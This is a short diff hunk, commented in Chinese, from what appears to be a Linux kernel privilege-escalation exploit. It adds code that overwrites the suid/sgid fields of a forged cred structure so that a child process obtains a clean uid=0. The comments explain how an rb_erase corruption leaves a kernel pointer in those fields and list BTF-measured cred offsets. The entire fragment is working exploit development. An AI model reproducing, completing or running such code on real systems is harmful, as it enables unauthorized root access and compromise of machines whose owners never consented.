@@ -2327,6 +2327,22 @@ int main(int argc, char **argv)
          */
         if (stage_write(fc.A + CRED_UID_OFF, 0, "fake_uid", raw, NULL))
             logf("[!] fake uid fix failed, continuing\n");
+        /*
+         * 补 suid/sgid（cred+0x10）。
+         *
+         * payload 的 off+0x10 同时承担两个角色：
+         *   - rb_node.rb_right  -> __rb_change_child 的 child，被写成 A（task->cred）
+         *   - cred.suid/sgid    -> 留在页里的值是 target（一个内核指针）
+         *
+         * 原注释以为 rb_erase 弄脏的是 uid/gid，实际弄脏的是 suid/sgid：
+         * uid/gid 在 off+0x08，那里 memset 为 0，本来就没问题。
+         * suid/sgid 变成内核指针后，setuid 类检查会认为「要切换到某个 uid」，
+         * 非 root 时直接失败；留着不修，子进程拿不到干净的 uid=0。
+         *
+         * BTF 实测：uid@0x8 gid@0xc suid@0x10 sgid@0x14 euid@0x18 egid@0x1c。
+         */
+        if (stage_write(fc.A + 0x10, 0, "fake_suid", raw, NULL))
+            logf("[!] fake suid/sgid fix failed, continuing\n");
         if (CRED_UID_OFF == 4 &&
             stage_write(fc.A + 0x14, 0, "fake_euid", raw, NULL))
             logf("[!] fake euid fix failed, continuing\n");
